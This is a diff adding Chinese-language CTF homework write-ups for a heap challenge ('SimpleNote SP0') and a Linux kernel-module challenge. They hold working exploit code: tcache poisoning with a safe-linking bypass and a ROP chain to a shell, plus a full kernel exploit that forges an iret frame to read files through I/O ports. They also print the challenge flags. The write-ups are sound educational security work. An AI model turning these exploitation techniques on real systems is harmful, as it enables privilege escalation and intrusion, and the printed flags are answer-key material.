@@ -348,15 +348,433 @@ int main(){
 	flag = `CTF{This_Is_a_SpeCia1_LLOVE_FOR_y0U@Do_Y0u_L1k3_mY_lOv3???}`
 
 # 3. SimpleNote SP0
+## 題目
 
+**SimpleNote SP0**
+
+Never Stop Heap Grooming!!!
+並附了 nc 連線和原始檔案 `dist/share/chal.c`
+## 分析
+##### 環境
+  ![[HW3-5_chexksec.png|347]]
+##### 程式碼：
+`chal.c` 可以對 note 進行四個功能 `add`、`delete`、`edit`、`show` 和一個 gift
+- gift 洩漏 stack 中的變數位址 -> 可以推得 `main` 的 saved RBP
+- 其中`add_note` 中的 `get_size()` 限制筆記的大小上限為 0x100，但 `get_index()`
+  ```C
+	int get_index(){
+		unsigned int index; scanf("%d", &index);
+		if (index > sizeof(SIZE_ARRAY)){   // 應該用元素個數 8，卻用了 sizeof = 16
+			puts("[x] Index out of the range");
+			exit(0);
+		}
+		return index;
+	}
+  ```
+   使用 `index > sizeof(SIZE_ARRAY)` 檢查範圍，`SIZE_ARRAY` 是 `unsigned short[8]`
+	- 合法 index = 0~7
+	- `sizeof(SIZE_ARRAY)` = 總 byte 數 = 16
+	
+	-> index 8~16 都能通過檢查 -> 可以<mark style="background: #FFF3A3A6;">越界存取</mark>！
+
+
+
+- 檢查 `SIZE_ARRAY`
+   ![[HW3-5_array.png]]
+   中間隔 0x20 = 32 byte，`SIZE_ARRAY` 的型別是 unsigned short，每個元素佔 2 bytes
+   --> padding 結束剛好是 `SIZE_ARRAY[15]`
+	  ```
+				   bss 記憶體（小到大）
+		   ┌───────────────┬────────────────┬─────────────────────────
+		   │   SIZE_ARRAY  │    padding     │        NOTE_ARRAY      
+		   ├───┬───┬───┬───┼────────────┬───┼───┬─────────────────────
+	index: │ 0 │ 1 │ … │ 7 │      …     │15 │16 │          …         
+		   └───┴───┴───┴───┴────────────┴───┼───┴─────────────┬───────
+		                                    │        0        │    …  
+		    ────────────────────────────────┴─────────────────┴───────
+	  ```
+   -> 可以造成位址重疊
+## 解題
+##### 流程
+1. `gift` 取得 saved RBP 位址
+2. **位址重疊**：
+   讓 `NOTE_ARRAY[0]` 的位址 = `SIZE_ARRAY[16]`的位址，   `add(16,0)` 佔據 `SIZE_ARRAY[16]` 的位置，再 `add(0, 0x100)` 建立 note0，`malloc()` 回傳的 heap 指標寫進 `NOTE_ARRAY[0]`
+   -> `show(16)`/`edit(16)` 從只能動 0x100 bytes 變成能讀寫一大片 heap
+2.  **獲得 libc base address**
+	1. 配置 9 個 chunk、釋放前 8 個：前 7 個進 tcache，第 8 個進 unsorted bin。
+	   進 unsorted bin 的 chunk 會被 glibc 自動寫入 libc 內部位址
+	2. 用 `show(16)` 讀取 unsorted bin 的 fd/bk，取得 libc 位址並計算 libc base
+3. Tcache poisoning 將 tcache 中的 next 指標透過 `edit(16)` 覆寫成 stack 上的 saved RBP
+   >有開 canary check -> 不能寫到 main 的 return address
+   
+4. 寫入 ROP chain，讓 `main` 返回時執行 `system("/bin/sh")` 並取得 flag。
+
+##### 實作
+1. 取得 saved RBP 位址
+	```python
+	r.sendlineafter(b"Note > ", b"5")
+	r.recvuntil(b"[!] gift: ")
+	gift_addr = int(r.recvline().strip(), 16)
+	saved_RBP = gift_addr + 0x10
+	assert saved_RBP % 16 == 0
+	```
+2. 讓 `NOTE_ARRAY[0]` 的位址 = `SIZE_ARRAY[16]`的位址，讓`show(16)`/`edit(16)` 讀寫大範圍 heap
+	```python
+	add(16, 0)
+	add(0, 0x100)
+	```
+3.  創造進入 unsorted bin 的 chunk
+	```python
+	# 前 7 個: tcache，第 8 個: unsorted bin
+	for index in range(1, 9):
+	    delete(index)
+	
+	# 第 8 個: unsorted bin
+	leak = show()
+	unsorted_fd = u64(leak[0x8a0:0x8a8])
+	unsorted_bk = u64(leak[0x8a8:0x8b0])
+	
+	log.info(f"unsorted fd={unsorted_fd:#x}")
+	log.info(f"unsorted bk={unsorted_bk:#x}")
+	assert unsorted_fd == unsorted_bk
+	```
+1. 獲得 libc base address
+	![[HW3-5_unsorted_offset.png]]
+	unsorted fd offset = `0x21ace0`
+	```python
+	UNSORTED_FD_OFFSET = 0x21ace0
+	libc_base = unsorted_fd - UNSORTED_FD_OFFSET
+	libc = ELF("/usr/lib/x86_64-linux-gnu/libc.so.6", checksec=False)
+	libc.address = libc_base
+	log.info(f"libc base={libc_base:#x}")
+	```
+2.  tcache 中的 next 指標透過 `edit(16)` 覆寫成 stack 上的 saved RBP
+	>`malloc(0)` 的 chunk 到 index 0：  0x20（最小的 chunk 大小）
+	>index 0 到 index 8：            8 × 0x110	（x86-64 glibc 的 chunk 大小：0x110）
+	>--> 總偏移：                         0x20 + 8 × 0x110 = 0x8a0
+	
+	```python
+	# 清空 tcache list
+	for index in range(1, 8):
+	    add(index, 0x100)
+	
+	add(8, 0x100)
+	delete(8)       # tcache list: 8
+	tcache_leak = u64(show()[0x8a0:0x8a8])   # chunk 8 next
+	log.info(f"tcache_leak >> 12={tcache_leak:#x}")   # safe-linking
+	
+	# Tcache poisoning: tcache list：8 -> 1。
+	add(8, 0x100)
+	delete(1)
+	delete(8)
+	
+	# chunk 8 的 tcache next 改成 saved_RBP
+	encoded_next = p64(saved_RBP ^ tcache_leak)
+	edit(16, b"A" * 0x8a0 + encoded_next)
+	```
+1. 建立 ROP chain： `system("/bin/sh")`
+	```python
+	libc_rop = ELF("/usr/lib/x86_64-linux-gnu/libc.so.6", checksec=False)
+	rop = ROP(libc_rop)
+	ret = libc_base + rop.find_gadget(["ret"]).address
+	pop_rdi = libc_base + rop.find_gadget(["pop rdi", "ret"]).address
+	system = libc.sym["system"]
+	binsh = libc_base + next(libc_rop.search(b"/bin/sh\x00"))
+	
+	chain = flat(
+	    0,          # fake saved RBP
+	    ret,        # stack alignment
+	    pop_rdi,
+	    binsh,
+	    system,
+	)
+	```
+1. chunk 8 的 tcache next（saved_RBP 的位址）改放 ROP
+	```python
+	# saved_RBP 改 ROP
+	add(8, 0x100)
+	add(10, 0x100)
+	edit(10, chain)
+	```
+2. 執行，獲得 flag
+	![[HW3-5_flag.png]]
+	flag = `CTF{I_th1nk_y0u_k20w_h0w_t0_l34k_1ibc_and_easy_t0_u3e_Us3_4fter_fr33_0verwrite_r3turn_address@btw_th1s_v3rsi0n_is_n3rf_v3ersion...s33_y0u_n3xt_time!!!???}`
 
 
 # 4. 獨屬於你的魔法
+## 題目
 
+**獨屬於你的魔法**
 
+找到獨屬於你的魔法吧
+並附了 nc 連線和原始檔案 `dist/share/chal.c`
+## 分析
+檢查題目檔案，略過 `usertoken`/、`secret/`、`PoW/`、`CTFuser/`、`settings.py` 等驗證檔案
+##### 資訊
+從 `README.md`：
+```md
+This is a linux kernel challenge environment project for CTF. It can use to pack your kernel challenge which startup by qemu.
+
+It support some functions, like Proof of Work(PoW)、verify CTFd token.
+```
+##### 系統流程
+從 `src/app.py` 可以看出系統整體流程為：
+1. 驗證：PoW、使用者
+2. 接收 exploit （下載的檔案被命名為 `exploit`）放入虛擬機 
+3. 啟動 QEMU 並將 exploit 提供給系統
+   ```c
+   subprocess.run(["./challenge/run.sh", output_path])
+   ```
+
+從 `src/challenge/run.sh`：
+- 啟動虛擬機
+   ```sh
+	if [ -z "$1" ] ...
+	else
+		echo "Exploit supplied"
+		# Exploit executable supplied as first argument
+		qemu-system-x86_64 \
+			...
+			-cpu qemu64,+smap,+smep \
+			-drive file=$1,format=raw,index=0,media=disk
+   ``` 
+   啟用 SMEP、SMAP
+   如果第一個命令列參數不是空的，就啟動虛擬機並將指定檔案作為磁碟掛載
+
+從 `src/challenge/initramfs.cpio/init`
+```bash
+cp /dev/sda /tmp/e
+chmod +x /tmp/e
+
+chmod 600 flag.txt
+
+insmod /driver/wand.ko
+
+setsid cttyhack setuidgid 1000 /bin/sh
+```
+1. 把 QEMU 啟動腳本掛載的磁碟內容複製到 `/tmp/e`，並賦予執行權限
+2. 初始為 UID/GID 1000 的低權限身分，`flag.txt` 只有 root 可以讀取和修改
+3. `insmod /driver/wand.ko` 把 `wand.ko` 載入 Linux Kernel
+   --> 檢查 `/driver/wand.ko`
+
+從 `src/challenge/initramfs.cpio/driver/wand.c`：
+```c
+struct iret_frame {
+	__u64 rip;
+	__u64 cs;
+	__u64 rflags;
+	__u64 rsp;
+	__u64 ss;
+};
+
+#define WAND_CAST _IOW(WAND_MAGIC, 0, struct iret_frame)
+```
+- 定義 `WAND_CAST`，讓 User Space 能向 Kernel Space 傳入 `iret_frame` 結構
+```c
+static long wand_ioctl(struct file *f, unsigned int cmd, unsigned long uarg) {
+	if (cmd != WAND_CAST) return -EINVAL;
+	if (atomic_xchg(&spell_cast, 1)) return -EPERM;
+	struct iret_frame fr;
+	if (copy_from_user(&fr, (void __user *)uarg, sizeof(fr))) return -EFAULT;
+
+	memset(magic_core, 0, sizeof(magic_core));
+	*((__u64 *)(magic_core + OFF_RIP))    = fr.rip;
+	*((__u64 *)(magic_core + OFF_CS))     = fr.cs;
+	*((__u64 *)(magic_core + OFF_RFLAGS)) = fr.rflags;
+	*((__u64 *)(magic_core + OFF_RSP))    = fr.rsp;
+	*((__u64 *)(magic_core + OFF_SS))     = fr.ss;
+
+	pr_alert("[wand] casting: rip=%llx cs=%llx rfl=%llx rsp=%llx ss=%llx\n",
+		 fr.rip, fr.cs, fr.rflags, fr.rsp, fr.ss);
+
+	void *pivot = magic_core;
+	unsigned long tramp = swapgs_restore_addr;
+
+	asm volatile(
+		"mov %0, %%rsp\n\t"
+		"jmp *%1\n\t"
+		:: "r"(pivot), "r"(tramp) : "memory"
+	);
+
+	__builtin_unreachable();
+}
+```
+1. 檢查使用者的請求是否合法：
+	- `cmd != WAND_CAST` 拒絕不支援的指令
+	- `atomic_xchg()` 限制整個模組只能接受一次有效指令嘗試
+	- `copy_from_user()` 將 User Space 傳入的資料複製至 Kernel Space
+2. 將 `iret_frame` 欄位寫入 Kernel 記憶體中的 `magic_core`，再把 Kernel stack 切換到 `magic_core`
+   -> RSP ← magic_core
+3. 跳到 `SWAPGS_RESTORE_ADDR`=`0xffffffff820015d0UL` 後，從 Kernel stack 取資料
+   -> 從 `magic_core` 的 stack layout 取資料
+4. iretq 使用 `magic_core + 128` 的 RIP/CS/RFLAGS/RSP/SS 並 return
+   -> RIP/CS/RFLAGS/RSP/SS <mark style="background: #FFF3A3A6;">可以控制</mark>！
+   > [!abstract] IOPL in RFLAGS
+   > `in` 和 `out` 是 CPU 用來直接讀寫硬體 I/O port 的指令，一般使用者程式執行時，CPU 會檢查權限，若權限不足就無法執行。
+   > `RFLAGS` 裡的 **IOPL 欄位控制使用者態能否執行 I/O 指令**
+   > - `IOPL` = 0：一般使用者態不能直接使用 I/O port
+   > - `IOPL` = 3：允許使用者態執行 `in`、`out`
+   
+   -> 可以把 RFLAGS 的 IOPL 設為 3 允許使用者輸入輸出
+   -> 程式從 kernel 返回 user 態後能執行 `in`、`out` 指令，操作 QEMU `fw_cfg` 的 I/O port 讀出 initramfs，把它視為 `cpio` 封裝檔並從其中解析出 `flag.txt`
+   > `fw_cfg`：QEMU 的虛擬裝置，可以讓客體 Linux 讀取 QEMU 預先放入的資料
+   
+
+## 解題
+##### 流程
+`exp.c`
+1. 開啟 `wand.ko` 建立的 `/dev/wand`取得 file descriptor
+2. 撰寫 exploit 函式 `win()`
+	1. 設定 `fw_cfg` 的資料項目
+	2. 從 `fw_cfg` 逐位元組讀取 initramfs
+	3. 解析 cpio，尋找並輸出 `flag.txt`
+3. 建立 user mode exploit，準備 `iret_frame`：
+	- `RIP`：指向 `win()`
+	- `RSP`：指定 user mode stack
+	- `CS`：user mode 程式碼段
+	- `SS`：user mode 堆疊段
+	- `RFLAGS`：將 IOPL 設為 3
+4. 將準備好的 `iret_frame` 傳給 `ioctl`，由 Kernel 寫入 `magic_core`，再將 `RSP` 切換到 `magic_core`
+5. 跳到 `swapgs_restore_addr` 執行 `iretq`，程式會按照 exploit 設定的 `RIP`、`RSP` 和 `RFLAGS` 返回 user mode 執行 `win()` 
+6. 系統把 QEMU 啟動腳本掛載的磁碟內容複製到 `/tmp/e`，並賦予執行權限 
+   -> shell 輸入`/tmp/e` 執行腳本
+
+##### 實作
+1. 寫 exploit 函式 `win()`
+   透過 QEMU 的 `fw_cfg` 介面讀取 initrd （初始 RAM 磁碟）資料
+	```c
+	static void win(void) {
+	
+	    // fw_cfg read u32
+	    uint32_t initrd_size = 0;
+	    asm volatile("outw %w0, %w1" :: "a"(FW_CFG_INITRD_SIZE), 
+		    "Nd"(FW_CFG_SEL)); // outw
+		    
+	    // inb_p：每次讀取 1 Byte，共讀取 4 Bytes，組成 initrd_size
+	    for (int i = 0; i < 4; i++)
+	        ((uint8_t *)&initrd_size)[i] = inb_p(FW_CFG_DATA);
+		
+		// 根據取得的 initrd_size 配置足夠的記憶體
+	    uint8_t *archive = malloc(initrd_size);
+	    if (!archive) {
+	        perror("malloc");
+	        exit(1);
+	    }
+	
+	    // 讀取完整的 initrd 資料
+	    asm volatile("outw %w0, %w1" :: "a"(FW_CFG_INITRD_DATA), "Nd"(FW_CFG_SEL));
+	    for (uint32_t i = 0; i < initrd_size; i++)
+	        archive[i] = inb_p(FW_CFG_DATA);
+	
+	    print_flag(archive, initrd_size);
+	    free(archive);
+	    exit(0);
+	}
+	```
+1. 寫完整的 `exp.c`
+	```c
+	struct iret_frame {
+	    uint64_t rip, cs, rflags, rsp, ss;
+	};
+	
+	#define WAND_CAST _IOW('a', 0, struct iret_frame)   // ioctl 指令編號，用於 User Space 向 Kernel Space 傳資料
+	
+	#define FW_CFG_SEL  0x510           // Selector Port，用於選擇要存取的資料項目
+	#define FW_CFG_DATA 0x511           // Data Port，用於讀取所選項目的資料
+	#define FW_CFG_INITRD_SIZE 0x000b   // initrd 大小的項目編號
+	#define FW_CFG_INITRD_DATA 0x0012   // initrd 原始內容的項目編號
+	
+	/*用 x86 的 inb 指令，從指定的 I/O Port（輸入／輸出埠）讀取 1 Byte 的資料*/
+	static inline uint8_t inb_p(uint16_t port) {
+	    uint8_t value;
+	    asm volatile("inb %w1, %b0" : "=a"(value) : "Nd"(port));
+	    return value;
+	}
+	...
+	
+	#define USER_STACK_SIZE (32 * 4096)     // 32 個 4 KB page
+	static uint8_t user_stack[USER_STACK_SIZE] __attribute__((aligned(16)));
+	
+	int main(void) {
+	    int fd = open("/dev/wand", O_RDWR);
+	    if (fd < 0) {
+	        perror("open /dev/wand");
+	        return 1;
+	    }
+		
+		// 讀取並保存目前 CPU 的 CS、SS 和 RFLAGS 暫存器內容
+	    uint64_t cs, ss, rflags;
+	    asm volatile("mov %%cs, %0" : "=r"(cs));
+	    asm volatile("mov %%ss, %0" : "=r"(ss));
+	    asm volatile("pushfq; pop %0" : "=r"(rflags));
+	
+	    rflags |= 0x200;       /* IF */
+	    rflags |= 0x3000;      /* IOPL = 3 */
+	    rflags &= ~(1ULL << 10); /* clear DF */
+	
+	    uint64_t stack_pointer = (uint64_t)(user_stack + USER_STACK_SIZE);
+	    stack_pointer &= ~0xfULL;
+	    stack_pointer -= 8;
+	
+	    struct iret_frame frame = {
+	        .rip = (uint64_t)win,
+	        .cs = cs,
+	        .rflags = rflags,
+	        .rsp = stack_pointer,
+	        .ss = ss,
+	    };
+	    
+	    if (ioctl(fd, WAND_CAST, &frame) < 0) perror("ioctl");
+	    return 1;
+	}
+	```
+	
+	**其中的組合語言說明：**
+	- %0：第一個輸出運算元
+	- "=r"：指定輸出使用通用暫存器
+	- `mov %%cs, %0`：將 `CS` 的內容存入變數 `cs`。
+	- `pushfq`：將內容 push 進 Stack
+	- `pop %0`：將 Stack 頂端的資料取出存入變數
+1. 在 Linux x86-64 環境中編譯 `exp.c`
+	```bash
+	gcc -static -O2 exp.c -o exp
+	```
+2. 將 `exp.c` 轉為可外部存取的 URL
+	1. 提供 exploit 的網址
+		進入 `exp.c` 檔案在的資料夾
+		```bash
+		python3 -m http.server 8000
+		```
+	2. 【可選】安裝 cloudfare
+		```powershell
+		winget install --id Cloudflare.cloudflared -e
+		```
+		
+		重新開啟 PowerShell
+	1. 產生 URL
+		```powershell
+		cloudflared tunnel --url http://localhost:8000
+		```
+		![[HW3-6_link.png]]
+		URL = `https://<遮住的內容>.trycloudflare.com/exp`
+		> 需要等一下才能連
+
+1. 進入 `exp` 所在資料夾，nc 連線到題目
+	```bash
+	================================
+	[!] solver/solve_pow.py <prefix> can caculate answer!
+	[+] Prefix: oURBW7NIGym9CouQ
+	[!] Your Answer :
+	```
+	
+	Your Answer: 填入另外用 `python3 solve_pow.py <prefix>` 算出來的答案，輸入 `y` 確定上傳資料
+1. 輸入  `https://<遮住的內容>.trycloudflare.com/exp` 進入 shell
+2. 輸入 `/tmp/e` 拿到 flag
+![[HW3-6_flag.png]]
+3. flag = `CTF{The_true_magic_is_in_the_journey_of_finding_it@I_believe_you_found_your_own_magic_on_your_own!!!}`
 # 5. 魔法少女まどか☆マギカ
 
-
+`CTF{I_want_to_erase_all_witches_before_they_are_even_born__I_will_erase_every_single_witch_in_every_universe__past_and_future_with_my_own_hands___I_dont_care_what_you_call_it__All_those_Magical_Girls_who_held_onto_their_hopes_and_fought_against_witches_I_dont_want_to_see_them_cry__I_want_them_to_stay_smiling_until_the_end__If_any_rule_or_law_stands_in_my_way__I_will_destroy_it__I_will_rewrite_it__That_is_my_prayer__That_is_my_wish__Now_grant_it__Incubator!!!}`
 
 ---
 ## 題目
